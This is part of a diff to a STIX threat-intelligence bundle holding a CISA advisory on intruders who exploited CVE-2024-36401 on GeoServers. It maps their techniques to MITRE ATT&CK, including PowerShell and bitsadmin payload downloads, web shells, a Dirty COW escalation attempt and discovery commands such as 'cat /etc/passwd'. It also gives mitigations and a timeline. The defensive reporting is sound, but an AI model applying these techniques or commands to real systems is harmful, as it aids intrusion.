Use\n\nActive Scanning: Vulnerability Scanning \\| T1595.002 \\| The cyber threat actors performed active scanning to identify vulnerabilities they could use for initial access.\n\nTable\u00a03. Resource Development\n\nTechnique Title \\| ID \\| Use\n\nAcquire Infrastructure: Virtual Private Server \\| T1583.003 \\| The cyber threat actors gained remote access to the victim\u2019s network using a desktop behind a virtual private server (VPS).\n\nTable 4. Initial Access\n\nTechnique Title \\| ID \\| Use\n\nExploit Public-Facing Application \\| T1190 \\| The cyber threat actors exploited CVE 2024-36401 on two of the organization\u2019s public-facing GeoServers.\n\nTable 5. Execution\n\nTechnique Title \\| ID \\| Use\n\nCommand and Scripting Interpreter: PowerShell \\| T1059.001 \\| The cyber threat actors used PowerShell to download a payload.\n\nTable 6. Defense Evasion\n\nTechnique Title \\| ID \\| Use\n\nIndirect Command Execution \\| T1202 \\| The cyber threat actors employed indirect command execution via web shells.\n\nTable 7. Persistence\n\nTechnique Title \\| ID \\| Use\n\nBITS Jobs \\| T1197 \\| The cyber threat actors abused BITS jobs.\n\nScheduled Task/Job: Cron \\| T1053.003 \\| The cyber threat actors established persistence through cron jobs.\n\nServer Software Component: Web Shell \\| T1505.003 \\| The cyber threat actors uploaded web shells for persistence.\n\nValid Accounts \\| T1078 \\| The cyber threat actors used valid accounts for persistence.\n\nTable 8. Privilege Escalation\n\nTechnique Title \\| ID \\| Use\n\nExploitation for Privilege Escalation \\| T1068 \\| The cyber threat actors attempted to exploit CVE-2016-5195 to escalate privileges.\n\nTable 9. Credential Access\n\nTechnique Title \\| ID \\| Use\n\nBrute Force \\| T1110 \\| The cyber threat actors used brute force techniques to obtain login credentials for web services.\n\nTable 10. Discovery\n\nTechnique Title \\| ID \\| Use\n\nAccount Discovery: Local Account \\| T1087.001 \\| The cyber threat actors used cat /etc/passwd to discover local users.\n\nFile and Directory Discovery \\| T1083 \\| The cyber threat actors used dir c:\\\\, dir d:\\\\, dir e:\\\\, and type c:\\\\ commands to identify files and directories on the SQL server.\n\nNetwork Service Discovery \\| T1046 \\| The cyber threat actors used fscan to identify SSH listeners and FTP servers.\n\nProcess Discovery \\| T1057 \\| The cyber threat actors used tasklist on the SQL server.\n\nRemote System Discovery \\| T1018 \\| The cyber threat actors performed ping sweeps of hosts within specific subnets.\n\nSystem Information Discovery \\| T1082 \\| The cyber threat actors used cat /etc/redhat-release and cat /etc/os-release commands to get Red Hat Enterprise Linux (RHEL) and Linux operating system information.\n\nSystem Network Configuration Discovery \\| T1016 \\| The cyber threat actors used ipconfig to check GeoServer 1\u2019s and the SQL server\u2019s network configurations.\n\nSystem Network Connections Discovery \\| T1049 \\| The cyber threat actors executed commands such as netstat to obtain a listing of network connections to or from the systems they compromised.\n\nSystem Owner/User Discovery \\| T1033 \\| The cyber threat actors used whoami on the SQL server.\n\nTable\u00a011. Command and Control\n\nTechnique Title \\| ID \\| Use\n\nIngress Tool Transfer \\| T1105 \\| The cyber threat actors used PowerShell and bitsadmin getfile to download payloads.\n\nProxy \\| T1090 \\| The cyber threat actors used a connection proxy to direct traffic from their C2 server.\n\nMitigations\n\nCISA recommends organizations implement the mitigations below to improve cybersecurity posture based on lessons learned from the engagement. These mitigations align with the Cross-Sector Cybersecurity Performance Goals (CPGs) developed by CISA and the National Institute of Standards and Technology (NIST). The CPGs provide a minimum set of practices and protections that CISA and NIST recommend all organizations implement. CISA and NIST based the CPGs on existing cybersecurity frameworks and guidance to protect against the most common and impactful threats, tactics, techniques, and procedures. Visit CISA\u2019s Cross-Sector Cybersecurity Performance Goals for more information on the CPGs, including additional recommended baseline protections.\n\nEstablish a vulnerability management plan that includes procedures for prioritization and emergency patching.\n\nPrioritize patching of known exploited vulnerabilities listed in the KEV catalog.\n\nCISA urges organizations to address KEV catalog vulnerabilities immediately.\n\nPrioritize patching vulnerabilities in high-risk systems, including public facing systems as they are attractive targets for threat actors.\n\nEnsure high-risk systems are identified and prioritized for rapid patching by implementing asset management practices and conducting an asset inventory.\n\nContinuously discover and validate internet-facing assets through automated asset management and scanning (e.g., attack surface management tools, vulnerability scanners).\n\nConsider using a configuration management database (CMDB) with discovery and vulnerability tools to enrich asset context and support automated prioritization.\n\nForm a dedicated team responsible for assessing and implementing emergency patches, this team should include representatives from IT, security, and relevant business units.\n\nMaintain, practice, and update cybersecurity IRPs\u00a0\\[CPG 2.S, 5.A\\].\n\nPrepare a written IRP policy and IRP with senior leadership support.\n\nThe policy should identify purpose and objectives, what constitutes an incident, prioritization or severity ratings of incidents, clear escalation procedures, IR personnel, and plans for notification, interaction and information sharing with media, law enforcement, and partners.\n\nThe IRP should identify:\n\nKey personnel with knowledge of the network\n\nKey resources and courses of action (COAs) for containment and eradication in the event of compromise.\n\nProcedures for granting third parties prompt access to networks and security tools.\n\nThis should include processes for expediating deployment of EDR and other security tools through change control boards (CCBs).\n\nThe IRP should include procedures for establishing out-of-band communications systems and accounts in case primary systems are compromised or not available (such as with ransomware incidents).\n\nPeriodically test the IRP under real-world conditions, such as via purple team engagements and tabletop exercises.\n\nDuring the test, include engagement with third party incident responders and external EDR agents and other tools.\n\nFollowing the test, update the IRP as necessary.\n\nSee CISA\u2019s Tabletop Exercise Packages for resources designed to assist organizations with conducting their own exercises.\n\nFor more information on IRPs, see the National Institute of Science and Technology\u2019s (NIST\u2019s) SP 800-61 Rev. 3, Incident Response Recommendations and Considerations for Cybersecurity Risk Management: A CSF 2.0 Community Profile.\n\nImplement comprehensive (i.e., large coverage) and verbose (i.e., detailed) logging and aggregate logs in an out-of-band, centralized location.\n\nPrepare SOCs with sufficient resources to monitor collected logs and responses to malicious cyber threat activity.\n\nConsider using a SIEM solution for log aggregation and management.\n\nIdentify, alert on, and investigate abnormal network activity (as threat actor activity generates unusual network traffic across all phases of the attack chain).\n\nAbnormal activity to look for includes:\n\nRunning scans to discover other network connected devices.\n\nRunning commands to list, add, or alter administrator accounts.\n\nUsing PowerShell to download and execute remote programs.\n\nRunning scripts not usually seen on a network.\n\nFor additional information, see joint guide Identifying and Mitigating Living off the Land Techniques, which provides prioritized detection recommendations that enable behavior analytics, anomaly detection, and proactive hunting.\n\nIn addition to the above, CISA recommends organizations implement the following mitigations based on threat actor activity:\n\nRequire phishing-resistant MFA\u00a0for access to all privileged accounts and email services accounts \\[CPG 2.H\\].\n\nImplement allowlisting for applications, scripts, and network traffic to prevent unauthorized execution and access.\n\nValidate Security Controls\n\nIn addition to applying mitigations, CISA recommends exercising, testing, and validating your organization\u2019s security program against the threat behaviors mapped to the MITRE ATT\\&CK Matrix for Enterprise framework in this advisory. CISA recommends testing your existing security controls inventory to assess how they perform against the ATT\\&CK techniques described in this advisory.\n\nTo get started:\n\nSelect an ATT\\&CK technique described in this advisory (see Table 3 through Table 11).\n\nAlign your security technologies against the technique.\n\nTest your technologies against the technique.\n\nAnalyze your detection and prevention technologies\u2019 performance.\n\nRepeat the process for all security technologies to obtain a set of comprehensive performance data.\n\nTune your security program, including people, processes, and technologies, based on the data generated by this process.\n\nCISA recommends continually testing your security program, at scale, in a production environment to ensure optimal performance against the MITRE ATT\\&CK techniques identified in this advisory.\n\nResources\n\nIncident Response Plan (IRP) Basics\n\nIdentifying and Mitigating Living Off the Land Techniques\n\nPhishing-Resistant Multi-Factor Authentication (MFA) Success Story: USDA\u2019s Fast IDentity Online (FIDO) Implementation\n\nDisclaimer\n\nThe information in this report is being provided \u201cas is\u201d for informational purposes only. CISA does not endorse any commercial entity, product, company, or service, including any entities, products, or services linked within this document. Any reference to specific commercial entities, products, processes, or services by service mark, trademark, manufacturer, or otherwise, does not constitute or imply endorsement, recommendation, or favoring by CISA.\n\nVersion History\n\nSeptember 23, 2025: Initial version.\n\nApendix: Key Events Timeline\n\nDate/Time \\| Relevant Host \\| Event\n\nJuly 1, 2024 \\| n/a \\| CVE-2024-36401 published.\n\nJuly 11, 2024 \\| GeoServer 1 \\| Initial Access to GeoServer 1.\n\nJuly 15, 2024 \\| n/a \\| CVE-2024-36401 added to CISA\u2019s Known Exploited Vulnerabilities Catalog.\n\nJuly 15, 2024 \\| GeoServer 1 \\| EDR detects Stowaway tool on GeoServer 1.\n\nJuly 24, 2024 \\| GeoServer 2 \\| Initial Access to GeoServer 2.\n\nJuly 31, 2024 \\| Web Server \\| Initial Access to Web Server.\n\nJuly 31, 2024 \\| SQL Server \\| Initial Access to SQL Server.\n\nAug. 1, 2024 \\| SQL Server, GeoServer 1 \\| Organization observes SQL Alert and contains SQL Server and GeoServer 1.\n\nAug. 1, 2024 \\| n/a \\| The impacted organization requested assistance from CISA.\n\nAug. 5, 2024 \\| n/a \\| CISA began forensic artifact analysis.\n\nAug. 6, 2024 \\| GeoServer 2 \\| Last observed threat actors\u2019 activity\u2014discovery commands on GeoServer 2.\n\nAug. 8 \u2013 Sept. 3, 2024 \\| n/a \\| CISA conducted their full incident response.\n\nNotes\n\n\\[1\\] \u201cGeoServer/GeoServer,\u201d GitHub, published July 1, 2024, hxxps://github.com/geotools/geotools/security/advisories/GHSA-w3pj-wh35-fq8w.\n\n\\[2\\] \u201cfirefart/dirtycow,\u201d GitHub, last modified 2021,\u00a0hxxps://github.com/firefart/dirtycow.\n\n\\[3\\] \u201cT4y1oR/RingQ\u201d GitHub, last modified February 19, 2025. hxxps://github.com/T4y1oR/RingQ.\n\n\\[4\\] \u201cshadow1ng/fscan,\u201d GitHub, last modified July 2025, hxxps://github.com/shadow1ng/fscan.\n\n\\[5\\] \u201cph4ntonn/Stowaway,\u201d GitHub, last modified April 2025,\u00a0hxxps://github.com/ph4ntonn/Stowaway.",
             "report_types": [
@@ -3918,76 +3561,76 @@
                 "vulnerability--c7684c8b-db7f-5b53-8530-d566c1ca17f6",
                 "vulnerability--c7a2266d-b236-5187-a8ef-3dbd864d8b7e",
                 "indicator--6f8611dd-6bff-5d07-b082-f7530eda2f33",
-                "relationship--c51235c4-7c23-49e4-ad0e-093d4bc04d18",
-                "relationship--eb95e146-8662-46c4-b939-f8a8308ada0e",
+                "relationship--3a71c125-dc68-4712-ad46-7ece14ee143f",
+                "relationship--2a9ff43e-b398-4ef8-b12f-6e7aa084f4b4",
                 "indicator--6921111b-d50f-57cf-83db-e2580acac19d",
-                "relationship--61dadee9-766a-423e-93d4-fb9b3d6952f9",
+                "relationship--dcd34bec-992e-40ab-abb9-bf6d6856f28b",
                 "indicator--3e3594ac-240b-52c5-bdc7-397ccc9fa9fd",
-                "relationship--7a0dd8a9-5a8b-465b-bc26-ee0db270bf26",
+                "relationship--9cf6a857-c95b-4727-83f5-8da14b95d563",
                 "indicator--2a6b3003-c31d-5428-a576-ca5ac68cbc42",
-                "relationship--e315ba4d-23b0-4f79-88c1-73efac57d1e7",
+                "relationship--eeb76fa7-99bc-4364-90c0-5c332b5f7cd7",
                 "indicator--c4bffb1d-a992-517e-9022-984be4529b46",
-                "relationship--754eca01-1c54-4ce4-a2d4-2068b84bf953",
+                "relationship--4b65eecc-f00f-43a3-b263-1b36ff3324b7",
                 "indicator--3ea40c15-327f-5ca0-9e0f-490f37f6e74f",
-                "relationship--46a4921a-0ff4-4161-808c-baa187b49ed5",
+                "relationship--ccd96825-9394-4bf9-a0b1-cda933c29b2b",
                 "indicator--364b9c6a-b490-5d15-b10a-9611bd260606",
-                "relationship--147c4796-ef8b-4a1f-830d-acb81979da8f",
+                "relationship--38d9252a-8989-4cac-a8db-0038ade9fcd3",
                 "indicator--47d8c814-cb03-5403-88fd-8da006634fe4",
-                "relationship--abb23483-d02c-43d8-815e-d13874aed95e",
+                "relationship--6f2e71e2-32ff-411f-bd2a-1389cb3e0224",
                 "indicator--162ae49e-fbbc-5829-89a2-93fa40dfc2cc",
-                "relationship--02b84bca-da26-4e36-9763-34be47870100",
+                "relationship--31559458-4cf0-41d8-91a1-80a14f7a20c5",
                 "indicator--8875d43a-91a9-54b0-a931-c8b0f5779d2d",
-                "relationship--0e5e7b50-72c0-4532-8259-3fe5fd3f60bb",
+                "relationship--c3bed38b-242b-48d1-b15c-57d02867f574",
                 "indicator--0093dc85-bd8b-53a2-8104-dec6f957c632",
-                "relationship--8552c558-49ab-4f42-ba0e-2d6b2bd45978",
+                "relationship--995bcaee-7616-4698-a155-26995cd51266",
                 "indicator--701da713-f1d2-5129-b755-b7b4a025d101",
-                "relationship--6f52a759-8e5d-4688-baa8-12abae382c6c",
+                "relationship--811b1168-f99d-4de2-b9cb-c3c4758d621c",
                 "indicator--d4e8fd12-fc1b-5f05-922c-23ad590c4f4c",
-                "relationship--cfd7b9d1-0b7c-4e25-a73e-357fe0e7b1b4",
+                "relationship--8e1c397b-6407-4a48-a63a-20838c63de1f",
                 "indicator--4e45ec5e-5dc2-5485-b17c-02b324a75e82",
-                "relationship--5f58a8b1-4108-4f91-8680-913b76afa0b1",
+                "relationship--01486f71-566f-4e03-b1f2-9015206fdc87",
                 "indicator--1835c5a8-a784-5f0b-8afe-48453156bd56",
-                "relationship--5c6a87cf-0901-4c42-a06e-30c6a36c2c11",
+                "relationship--8d2c8750-1beb-4b78-b20c-0b5f75e04b3a",
                 "indicator--7d6bbfb0-4bdf-50ef-b341-8b9a9b227e7a",
-                "relationship--d4fa6236-e071-4659-8635-0f24150ef58a",
+                "relationship--aa088e7b-b991-49ed-8415-e31b992fcce6",
                 "indicator--0e91204c-20dc-5afa-a080-2d014fe55662",
-                "relationship--697da901-37fe-4204-814c-49a5535b08d2",
+                "relationship--b63661d0-55fd-4770-8b6f-7ec72b92e89c",
                 "indicator--7ab1c507-04c5-5027-95f7-d1a0a3ae58ac",
-                "relationship--fabe9e4a-3317-4aa7-9c8d-2405ccc8c592",
+                "relationship--16a7af98-c8fa-4f12-86d5-f98a166e9716",
                 "indicator--82b791f9-4553-5cc7-9a96-344af0f00cca",
-                "relationship--14f1fd5e-ed67-4522-a1c2-c7a8d7203baf",
+                "relationship--f3bffcaf-b656-4915-a595-729de865a5fa",
                 "indicator--8c2b52cc-0a23-505e-af59-7b07eff60905",
-                "relationship--fa0f8767-7283-4b7f-9cc1-114609259921",
+                "relationship--41f86616-9fd8-4b45-adef-59521e6088cf",
                 "indicator--a606b18f-429e-5597-aeae-581cad91862b",
-                "relationship--ce349178-0284-4eb9-8d15-7fdee41ed520",
+                "relationship--d1cda09d-0ca8-4126-ad5c-2bee8f6cfe62",
                 "indicator--510bdd5b-3174-5ae6-bd0f-dc6cea12b8fe",
-                "relationship--c38cbdf8-03ec-4af5-b06e-705193349fba",
+                "relationship--f571b6e5-4f6f-4aab-907b-992580b98f12",
                 "indicator--3a81f19e-eb1f-5656-991e-d08700833909",
-                "relationship--a0b860a0-3cb0-40a0-bd78-b047cbb01f6a",
+                "relationship--2a078895-8198-43e9-9d01-80f4fafc7298",
                 "indicator--38232e35-2752-5e98-9376-01cc63fc3d72",
-                "relationship--b62e43eb-9359-417b-a56c-02de564ed5d0",
+                "relationship--c03bef27-a9a4-407a-a25b-d4a2bacfbcb3",
                 "indicator--2ec9b4d1-6e0e-5f8a-9666-dfc07c22377f",
-                "relationship--b1c15daf-be44-44e2-a279-3ac6bb0363ff",
+                "relationship--5cf9cf28-2cdb-4183-9403-06ce025d07a6",
                 "indicator--55c244de-3ecd-5e51-9afe-cf7c020d811a",
-                "relationship--eb781414-0a1f-4e23-9208-d60a6a41bb37",
+                "relationship--e724ebac-783c-4b7b-b7d5-a266df58aaac",
                 "indicator--9364a076-8657-5771-8a9c-f99c101dcb13",
-                "relationship--38cc0c68-dba1-4341-ae02-71546aca1b09",
+                "relationship--32329cd9-8e6b-4ba2-be32-1f2120416127",
                 "indicator--e1890abc-5796-5490-8a2e-1097aeec9d51",
-                "relationship--a0fb3072-8a77-4014-a37e-10469a11772a",
+                "relationship--f8683038-e570-4b1d-9ccc-c7ccb4f0298c",
                 "indicator--7fe97561-efe8-56fe-8751-c184db92be21",
-                "relationship--40c99ae7-0d80-4399-ace5-a5dff8f71141",
+                "relationship--95c27089-4e29-4fa4-b654-48170b667234",
                 "indicator--8959818e-a2fc-5eb4-a81c-cd5d9fde01b1",
-                "relationship--dbd418a5-d03c-4ff3-8156-0433f4dcab69",
+                "relationship--a3b665fa-aa6a-45a2-9485-1fab80287cb0",
                 "indicator--6a70cdf6-dfc9-551e-a1a2-91118107664b",
-                "relationship--91e3aef2-04d7-4cda-9bfa-b968b30b1430",
+                "relationship--cc5290d5-6e28-49f1-ba84-5be1001f0277",
                 "indicator--39038b7e-387c-5c3d-a182-f8197330ef9a",
-                "relationship--2ab87423-221f-4f18-bb96-27b9f8241c9f",
+                "relationship--8e9187d5-3105-452b-9af1-365f3014141e",
                 "indicator--22ccbc46-6e55-597d-9991-40c242c1b66e",
-                "relationship--6e0bd279-91ec-4bba-a12d-963dc37b69d6",
+                "relationship--93a27f02-df99-4b4d-849d-99041640f7dc",
                 "indicator--28f2a12d-5f4c-5a83-8cae-f3ff2b5befd3",
-                "relationship--238f7612-ee0c-4d51-a8c3-611f4db19d70",
+                "relationship--2b3b473f-6746-4536-bc8d-44cbb478cdac",
                 "indicator--2f072a79-f949-5083-95ee-420e529b37e6",
-                "relationship--6a6b42c2-8fec-48ad-b311-c8aadaf8af36",
+                "relationship--d54528e5-c00d-47d2-a8ac-42cc2d6f56d0",
                 "artifact--02de3e90-a8b9-5d0b-bd85-926fe84e5206"
             ],
             "external_references": [
